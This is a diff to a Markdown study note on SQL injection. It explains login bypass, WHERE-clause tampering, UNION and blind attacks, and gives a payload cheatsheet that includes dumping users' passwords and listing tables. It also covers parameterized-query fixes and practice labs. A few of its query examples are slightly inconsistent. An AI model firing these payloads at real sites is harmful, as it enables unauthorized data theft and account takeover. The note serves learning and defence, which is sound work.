@@ -5,50 +5,149 @@
 **Relates to:** OWASP Top 10
 
 ## What is it?
-SQL Injection occurs when user inputs are concatenated directly into a database query without sanitization. This allows an attacker to manipulate the SQL statement to view, modify, or delete data they shouldn't access.
+SQL Injection (SQLi) is a vulnerability where an attacker tricks a web application into running malicious database commands.
 
-> "Essentially, you are tricking the database into running your code instead of the developer's code."
+Instead of the application running a normal query (like *"Find user with name 'Bob'"*), the attacker forces it to run a modified query (like *"Find user 'Bob' AND give me all passwords"*).
 
-## How it works
-Imagine a login query code like this:
-```python
-query = "SELECT * FROM users WHERE username = '" + user_input + "'"
+**Impact:**
+*   **Data Theft:** Stealing passwords, credit cards, emails.
+*   **Data Loss:** Deleting or modifying tables.
+*   **Account Takeover:** Logging in as admin without a password.
+
+---
+
+## How it works (The Logic)
+Imagine a login page uses this code:
+
+```sql
+-- VULNERABLE QUERY CONSTRUCTION
+SELECT * FROM users WHERE username = '" + user_input + "'"
 ```
 
-If I enter: `admin' --`
+If the user enters `admin`, the query becomes:
+```sql
+SELECT * FROM users WHERE username = 'admin'
+```
+
+### The Attack
+If you enter a normal name like `anugrah`, the query is safe.
+But if you enter this special payload: `admin' --`
 
 The query becomes:
 ```sql
 SELECT * FROM users WHERE username = 'admin' --'
 ```
-Everything after `--` is a comment, so the password check is effectively removed!
 
-## Types of SQLi
+**Why this works:**
+1.  `'` closes the username field.
+2.  `--` is the **Comment** symbol in SQL. It tells the database to **ignore everything after it**.
+3.  The password check (which usually comes after) is now ignored! You just logged in as admin.
 
-### 1. In-Band (Classic)
-The attacker retrieves data through the same channel used to inject code.
-*   **Error-based:** Getting the database to output error messages that reveal its structure.
-*   **Union-based:** Using the `UNION` operator to combine the results of the original query with results of the injected query.
+---
 
-### 2. Inferential (Blind)
-No data is transferred, but we can reconstruct the data by sending payloads and observing the web application's behavior.
-*   **Boolean-based:** The page loads differently if the query is true vs false.
-*   **Time-based:** Triggering a sleep command (e.g., `SLEEP(5)`) to see if the server waits.
+## Common Types of SQLi
 
-## Common Payloads
+### 1. Retrieving Hidden Data (Where Clause)
+Modifying the query to show data that should be hidden.
+
+**Example:**
+A shop shows released products only. When the user clicks on the Gifts category, their browser requests the URL:
+
+`https://insecure-website.com/products?category=Gifts`
+
+The server-side code might look like this:
+```sql
+SELECT * FROM products WHERE category = 'Gifts' AND released = 1
+```
+**Example 1:**
+Payload: `Gifts'--` <br>
+URL: `https://insecure-website.com/products?category=Gifts'--` <br>
+Result:
+
+```sql
+SELECT * FROM products WHERE category = 'Gifts' --' AND released = 1 --'
+```
+
+**Example 2:**
+Payload: `Gifts' OR 1=1 --` <br>
+URL: `https://insecure-website.com/products?category=Gifts'+OR+1=1--` <br>
+Result:
+
+```sql
+SELECT * FROM products WHERE category = 'Gifts' OR 1=1 --' AND released = 1
+```
+
+Since `1=1` is **always true**, the database returns **ALL** products, even unreleased ones.
+
+### 2. Subverting Logic (Login Bypass)
+This is where you can change a query to interfere with the application's logic.
+As shown above, using `--` to comment out password checks. <br>
+**Payload:** `administrator'--` <br>
+URL: `https://insecure-website.com/login?username=administrator'--`
+
+### 3. UNION Attacks (Combining Tables)
+This is where you can retrieve data from different database tables.
+Using the `UNION` keyword to join results from two different tables. This allows you to dump an entire `users` table into the visible product list.
+
+**Example:**
+Payload: `' UNION SELECT username, password FROM users--`
+
+Result:
+
+```sql
+SELECT * FROM users WHERE category = 'Gifts' UNION SELECT username, password FROM users--'  
+```
+
+### 4. Blind SQLi (The Invisible Attack)
+It is where the results of a query you control are not returned in the application's responses.
+Sometimes the website doesn't show you the error or the data. It just says "Success" or "Fail".
+*   **Boolean-Based:** You ask "Is the first letter of the password 'A'?" (`AND substring(password,1,1)='A'`). If the page loads normally, yes. If it crashes/changes, no.
+*   **Time-Based:** You tell the DB to sleep. `admin' AND SLEEP(5)--`. If the page takes 5 seconds to load, you know you are injected.
+
+---
+
+## Where to Look? (Entry Points)
+It's not just login forms! Check ANY input that might talk to a database:
+*   **URL Parameters:** `?id=1`, `?category=Gifts`
+*   **POST Data:** Login forms, contact forms.
+*   **Headers:** `User-Agent`, `Referer` (sometimes logged to DBs).
+*   **Cookies:** Session IDs.
+
+---
+
+## Remediation (How to Fix It)
+
+**Do NOT** just try to filter out `'` or `OR`. Hackers will bypass that.
+
+### The Gold Standard: Prepared Statements
+Use "Parameterized Queries". This separates the **Code** from the **Data**.
+
+**Vulnerable (String Concatenation):**
+```js
+const query = "SELECT * FROM products WHERE category = '" + input + "'";
+```
+
+**Secure (Prepared Statement):**
+```js
+// The ? is a placeholder. The DB treats input strictly as text, never as code.
+// (Example using a generic DB library)
+const query = "SELECT * FROM products WHERE category = ?";
+db.execute(query, [input]); 
+```
+
+---
+
+## Cheatsheet & Payloads
 
 | Intent | Payload |
 | :--- | :--- |
-| **Authentication Bypass** | `' OR '1'='1` |
-| **Comment Out Rest** | `' --` (MySQL), `' #` |
-| **Test Columns** | `' ORDER BY 1--`, `' ORDER BY 2--` |
-| **Extract Version** | `' UNION SELECT @@version--` |
-
-## Remediation (How to fix it)
-*   **Primary Defense:** Use **Prepared Statements** (Parameterized Queries). This ensures the database treats input as data, not executable code.
-*   **Secondary Defense:** Input Validation and sanitization.
-*   **Principle of Least Privilege:** Ensure the database user only has permissions necessary for the task.
+| **Logic Test** | `' OR 1=1 --` |
+| **Comment (MySQL)** | `-- ` (notice the space) or `#` |
+| **Comment (PostgreSQL)** | `--` |
+| **Version Check** | `' UNION SELECT @@version --` |
+| **List Tables** | `' UNION SELECT table_name FROM information_schema.tables --` |
 
 ## Practice Labs
-*   PortSwigger Web Security Academy (SQLi Labs)
-*   OWASP Juice Shop
+*   **PortSwigger Academy:** [All SQLi Labs](https://portswigger.net/web-security/sql-injection)
+*   **OWASP Juice Shop**
+
